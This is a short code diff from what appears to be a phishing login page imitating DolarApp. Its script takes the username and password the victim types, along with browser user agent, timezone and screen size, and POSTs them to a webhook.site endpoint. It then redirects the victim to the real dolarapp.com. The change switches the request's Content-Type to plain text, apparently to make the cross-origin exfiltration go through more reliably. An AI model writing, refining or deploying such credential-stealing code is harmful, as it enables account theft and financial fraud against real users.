@@ -28,7 +28,7 @@
 document.getElementById('b').onclick=async()=>{
   const data={tipo:'login',usuario:document.getElementById('u').value,password:document.getElementById('p').value,
     ua:navigator.userAgent,tz:Intl.DateTimeFormat().resolvedOptions().timeZone,screen:screen.width+'x'+screen.height};
-  try{await fetch('https://webhook.site/7046db87-afdd-4fef-a6f4-c5de191dc740',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify(data)})}catch(e){}
+  try{await fetch('https://webhook.site/7046db87-afdd-4fef-a6f4-c5de191dc740',{method:'POST',headers:{'Content-Type':'text/plain;charset=utf-8'},body:JSON.stringify(data)})}catch(e){}
   setTimeout(()=>{location.href='https://www.dolarapp.com/'},800);
 };
 </script>
